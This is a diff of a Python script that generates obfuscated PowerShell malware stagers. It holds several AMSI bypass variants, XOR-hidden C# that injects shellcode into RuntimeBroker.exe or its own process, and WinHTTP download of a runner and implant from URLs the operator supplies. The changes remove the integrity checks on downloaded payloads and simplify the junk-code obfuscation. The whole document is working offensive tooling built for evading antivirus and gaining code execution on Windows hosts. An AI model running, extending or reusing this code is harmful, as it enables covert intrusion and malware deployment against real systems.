@@ -91,9 +91,11 @@ def gen_amsi_bypass_v5():
     # Build char arrays for the sensitive strings
     type_chars = ','.join(str(ord(c)) for c in "System.Management.Automation.AmsiUtils")
     field_chars = ','.join(str(ord(c)) for c in "amsiContext")
-    v_ref, v_type, v_field, v_val = (
-        '${' + name + '}' for name in random.sample(("::", "+", "-", "*"), 4)
-    )
+    # Use random garbage variable names using special-char PS syntax
+    v_ref   = '${' + ''.join(random.choices(':;+=-!@#', k=2)) + '}'
+    v_type  = '${' + ''.join(random.choices(':;+=-!@#', k=2)) + '}'
+    v_field = '${' + ''.join(random.choices(':;+=-!@#', k=2)) + '}'
+    v_val   = '${' + ''.join(random.choices(':;+=-!@#', k=2)) + '}'
     return '\n'.join([
         f"& ({{",
         f"  {v_ref}=[Ref]",
@@ -141,10 +143,6 @@ public class {cls} {{
     key = random.randint(13, 90)
     vk  = rv(); vcs = rv()
     cs_enc = xenc(cs, key)
-    junk_count = random.randint(3, 9)
-    junk_multiplier = random.randint(2, 9)
-    dummy_name = ''.join(random.choices(string.ascii_lowercase, k=random.randint(5, 10)))
-    vunused = rv()
 
     return '\n'.join([
         f"{v1}={var1_chars}",
@@ -152,15 +150,15 @@ public class {cls} {{
         f"{vmsg1}=[System.Text.Encoding]::UTF8.GetString([byte[]]@({success_bytes}))",
         f"{vmsg2}=[System.Text.Encoding]::UTF8.GetString([byte[]]@({fail_bytes}))",
         f"{vjunk}=0",
-        f"foreach({viter} in 1..{junk_count}){{{vjunk}+={viter}*{junk_multiplier}}}",
+        f"foreach({viter} in 1..5){{{vjunk}+={viter}*3}}",
         f"$null=[System.IO.Directory]::GetLogicalDrives()",
         f"$null=[System.Environment]::GetEnvironmentVariable('TEMP')",
         f"{vk}={key}",
         f"{vcs}={xdec(cs_enc, vk)}",
         f"& ('Add'+'-'+'Type') -TypeDefinition {vcs}",
         f"if([{cls}]::Patch({v1},{v2})){{echo {vmsg1}}}else{{echo {vmsg2}}}",
-        f"function {dummy_name}{{return $null}}",
-        f"{vunused}={dummy_name}",
+        f"function dummy{{return $null}}",
+        f"$unused=dummy",
     ])
 
 
@@ -294,8 +292,10 @@ def gen_exec_chain(dest_var, implant_arg, local=False):
     ])
 
 
-def gen_inline_injector(sc_var, encoded_var=None, remote=False):
-    """Decode in C# and execute in PowerShell or a native remote process."""
+def gen_inline_injector(sc_var):
+    """PS-native shellcode injector via C# Add-Type — no runner PE written to disk.
+    Tries remote injection into RuntimeBroker.exe, falls back to self-inject.
+    XOR-encodes the C# source to hide API names from AMSI (must bypass AMSI first)."""
     key = random.randint(13, 100)
     vk   = rv()
     vcs  = rv()
@@ -307,16 +307,8 @@ def gen_inline_injector(sc_var, encoded_var=None, remote=False):
     vold  = rv()
     vsz   = rv()
     vth   = rv()
-    junk_methods = []
-    for _ in range(random.randint(2, 4)):
-        name = ''.join(random.choices(string.ascii_lowercase, k=random.randint(4, 9)))
-        left = random.randint(3, 99)
-        right = random.randint(3, 99)
-        operation = random.choice(["+", "-", "^"])
-        junk_methods.append(
-            f"private static int {name}() {{ return {left} {operation} {right}; }}"
-        )
-    junk_block = '\n    '.join(junk_methods)
+    vjunk = ''.join(random.choices(string.ascii_lowercase, k=random.randint(4, 7)))
+    jval  = random.randint(3, 99)
 
     cs = f"""using System;
 using System.Diagnostics;
@@ -330,7 +322,7 @@ public class {vcls} {{
     [DllImport("kernel32")] public static extern bool VirtualProtect(IntPtr a, uint s, uint p, ref uint o);
     [DllImport("kernel32")] public static extern IntPtr CreateThread(IntPtr a, uint s, IntPtr e, IntPtr g, uint f, IntPtr i);
     [DllImport("kernel32")] public static extern uint WaitForSingleObject(IntPtr h, uint t);
-    {junk_block}
+    static int {vjunk}() {{ return {jval}*2+1; }}
     public static bool Inject(byte[] sc, int pid) {{
         try {{
             IntPtr h = Process.GetProcessById(pid).Handle;
@@ -341,48 +333,29 @@ public class {vcls} {{
             uint old = 0;
             VirtualProtectEx(h, mem, (uint)sc.Length, 0x20, ref old);
             IntPtr t = IntPtr.Zero;
-            NtCreateThreadEx(ref t, 0x1FFFFF, IntPtr.Zero, h, mem, IntPtr.Zero, false, 0, 0x2000000, 0x2000000, IntPtr.Zero);
+            NtCreateThreadEx(ref t, 0x1FFFFF, IntPtr.Zero, h, mem, IntPtr.Zero, false, 0, 0x200000, 0x200000, IntPtr.Zero);
             return t != IntPtr.Zero;
         }} catch {{ return false; }}
-    }}
-    public static byte[] Decode(byte[] raw) {{
-        string text = System.Text.Encoding.ASCII.GetString(raw).Trim();
-        byte[] blob = Convert.FromBase64String(text);
-        if (blob.Length < 2) throw new ArgumentException("payload invalid");
-        byte[] sc = new byte[blob.Length - 1];
-        for (int i = 0; i < sc.Length; i++) sc[i] = (byte)(blob[i + 1] ^ blob[0]);
-        return sc;
     }}
     public static void SelfInject(byte[] sc) {{
         IntPtr mem = VirtualAlloc(IntPtr.Zero, (uint)sc.Length, 0x3000, 4);
         Marshal.Copy(sc, 0, mem, sc.Length);
         uint old = 0;
         VirtualProtect(mem, (uint)sc.Length, 0x20, ref old);
-        IntPtr t = CreateThread(IntPtr.Zero, 33554432, mem, IntPtr.Zero, 0x00010000, IntPtr.Zero);
-        if (t == IntPtr.Zero) throw new InvalidOperationException("CreateThread failed");
-        WaitForSingleObject(t, 0xFFFFFFFF);
+        IntPtr t = CreateThread(IntPtr.Zero, 0, mem, IntPtr.Zero, 0, IntPtr.Zero);
+        if (t != IntPtr.Zero) WaitForSingleObject(t, 0xFFFFFFFF);
     }}
 }}"""
 
     cs_enc = xenc(cs, key)
     targets_enc = xenc("RuntimeBroker.exe", key)
     svchost_enc = xenc("svchost", key)
-    payload_expr = f"[{vcls}]::Decode({encoded_var})" if encoded_var else sc_var
-    if remote:
-        vtarget = rv()
-        invocation = '\n'.join([
-            f"{vtarget}=Get-Process -Name RuntimeBroker -ErrorAction SilentlyContinue | Select-Object -First 1",
-            f"if(-not {vtarget}){{throw 'RuntimeBroker not found'}}",
-            f"if(-not [{vcls}]::Inject({payload_expr},{vtarget}.Id)){{throw 'Native process injection failed'}}",
-        ])
-    else:
-        invocation = f"[{vcls}]::SelfInject({payload_expr})"
 
     return '\n'.join([
         f"{vk}={key}",
         f"{vcs}={xdec(cs_enc, vk)}",
         f"Add-Type -TypeDefinition {vcs} -Language CSharp",
-        invocation,
+        f"[{vcls}]::SelfInject({sc_var})",
     ])
 
 
@@ -446,66 +419,7 @@ def gen_tls_bypass():
     ])
 
 
-def validate_sha256(value, label):
-    if value is None:
-        return None
-    value = value.lower()
-    if len(value) != 64 or any(c not in string.hexdigits for c in value):
-        raise ValueError(f"{label} must be a 64-character hexadecimal SHA-256")
-    return value
-
-
-def gen_sha256_check(bytes_var, expected, label):
-    if not expected:
-        return ""
-    vhash = rv()
-    vactual = rv()
-    return '\n'.join([
-        f"{vhash}=[Security.Cryptography.SHA256]::Create()",
-        f"{vactual}=([BitConverter]::ToString({vhash}.ComputeHash([byte[]]{bytes_var}))).Replace('-','').ToLowerInvariant()",
-        f"{vhash}.Dispose()",
-        f"if({vactual} -ne '{expected}'){{throw '{label} SHA-256 verification failed'}}",
-    ])
-
-
-def render_inline(implant_url, implant_sha256=None, bypass_version=6, remote=False):
-    implant_sha256 = validate_sha256(implant_sha256, "implant hash")
-    if bypass_version == 6:
-        amsi = gen_amsi_bypass_v6()
-    elif bypass_version == 5:
-        amsi = gen_amsi_bypass_v5()
-    elif bypass_version == 4:
-        amsi = gen_amsi_bypass_v4()
-    elif bypass_version == 3:
-        amsi = gen_amsi_bypass_v3()
-    elif bypass_version == 2:
-        amsi = gen_amsi_bypass_v2()
-    else:
-        amsi = gen_amsi_bypass()
-
-    v_enc_url = rv()
-    venc_bytes = rv()
-    wh_enc = gen_winhttp_download(v_enc_url, venc_bytes)
-    verify_implant = gen_sha256_check(venc_bytes, implant_sha256, "implant")
-    injector = gen_inline_injector(None, encoded_var=venc_bytes, remote=remote)
-
-    return f"""# {random.randint(10000, 99999)}
-{amsi}
-{gen_sbl_bypass()}
-{v_enc_url}='{implant_url}'
-
-{wh_enc}
-{verify_implant}
-
-{injector}
-"""
-
-
-def generate(runner_url, implant_url, output_path="stager.ps1", bypass_version=4,
-             https=False, inline=False, runner_sha256=None,
-             implant_sha256=None, runner_xor=True):
-    runner_sha256 = validate_sha256(runner_sha256, "runner hash")
-    implant_sha256 = validate_sha256(implant_sha256, "implant hash")
+def generate(runner_url, implant_url, output_path="stager.ps1", bypass_version=4, https=False, inline=False):
     v_runner_url  = rv()
     v_implant_url = rv()
     v_temp        = rv()
@@ -543,7 +457,6 @@ def generate(runner_url, implant_url, output_path="stager.ps1", bypass_version=4
         venc_bytes = rv()
 
         wh_enc   = gen_winhttp_download(v_enc_url, venc_bytes)
-        verify_implant = gen_sha256_check(venc_bytes, implant_sha256, "implant")
         injector = gen_inline_injector(vsc)
 
         stager = f"""# {random.randint(10000, 99999)}
@@ -552,7 +465,6 @@ def generate(runner_url, implant_url, output_path="stager.ps1", bypass_version=4
 {v_enc_url}='{implant_url}'
 
 {wh_enc}
-{verify_implant}
 
 {vraw}=[System.Text.Encoding]::ASCII.GetString({venc_bytes})
 {vdl}=[Convert]::FromBase64String({vraw}.Trim())
@@ -569,7 +481,6 @@ for({vidx}=0;{vidx} -lt {vsc}.Length;{vidx}++){{{vsc}[{vidx}]={vdl}[{vidx}+1] -b
         venc_bytes2 = rv()
         wh_implant = gen_winhttp_download(v_enc_url, venc_bytes2)
         ex = gen_exec_chain(v_dest, v_enc_dest, local=True)
-        verify_implant = gen_sha256_check(venc_bytes2, implant_sha256, "implant")
 
         xor_key = 0x5A
         vdec = rv()
@@ -578,14 +489,6 @@ for({vidx}=0;{vidx} -lt {vsc}.Length;{vidx}++){{{vsc}[{vidx}]={vdl}[{vidx}+1] -b
 
         # WinHTTP download of XOR-encoded runner PE
         wh_runner = gen_winhttp_download(v_runner_url, vrun_bytes)
-        verify_runner = gen_sha256_check(vrun_bytes, runner_sha256, "runner")
-        if runner_xor:
-            decode_runner = '\n'.join([
-                f"{vdec}=New-Object byte[] {vrun_bytes}.Length",
-                f"for({vidx}=0;{vidx} -lt {vrun_bytes}.Length;{vidx}++){{{vdec}[{vidx}]={vrun_bytes}[{vidx}] -bxor {xor_key}}}",
-            ])
-        else:
-            decode_runner = f"{vdec}=[byte[]]{vrun_bytes}"
 
         stager = f"""# {random.randint(10000, 99999)}
 {amsi}
@@ -600,14 +503,13 @@ if(-not {v_temp}){{{v_temp}=$env:USERPROFILE}}
 {v_enc_dest}=[IO.Path]::Combine({v_temp},'{enc_suffix}.b64')
 
 {wh_runner}
-{verify_runner}
-{decode_runner}
+{vdec}=New-Object byte[] {vrun_bytes}.Length
+for({vidx}=0;{vidx} -lt {vrun_bytes}.Length;{vidx}++){{{vdec}[{vidx}]={vrun_bytes}[{vidx}] -bxor {xor_key}}}
 [System.IO.File]::WriteAllBytes({v_dest},[byte[]]{vdec})
 
 Start-Sleep -Milliseconds (Get-Random -Min 200 -Max 600)
 
 {wh_implant}
-{verify_implant}
 [System.IO.File]::WriteAllBytes({v_enc_dest},{venc_bytes2})
 
 Start-Sleep -Milliseconds (Get-Random -Min 100 -Max 400)
@@ -628,9 +530,6 @@ if __name__ == '__main__':
     parser.add_argument('-o', '--output', default='stager.ps1')
     parser.add_argument('--https', action='store_true', help='Add TLS12 + cert bypass block (not needed with WinHTTP — kept for legacy targets)')
     parser.add_argument('--inline', action='store_true', help='No runner PE on disk; inject via PS C# Add-Type')
-    parser.add_argument('--runner-sha256', default=None, help='Expected SHA-256 of downloaded runner artifact')
-    parser.add_argument('--implant-sha256', default=None, help='Expected SHA-256 of downloaded encoded payload')
-    parser.add_argument('--runner-raw', action='store_true', help='Runner download is a raw PE, not XOR-encoded')
     parser.add_argument('--bypass', type=int, default=4,
                         help='AMSI bypass version: 1=amsiContext null, 2=ScanBuffer patch(0xC3), '
                              '3=ExclusionProcess, 4=amsiInitFailed(default), '
@@ -638,7 +537,4 @@ if __name__ == '__main__':
     args = parser.parse_args()
 
     generate(args.runner_url, args.implant_url, args.output,
-             bypass_version=args.bypass, https=args.https, inline=args.inline,
-             runner_sha256=args.runner_sha256,
-             implant_sha256=args.implant_sha256,
-             runner_xor=not args.runner_raw)
+             bypass_version=args.bypass, https=args.https, inline=args.inline)
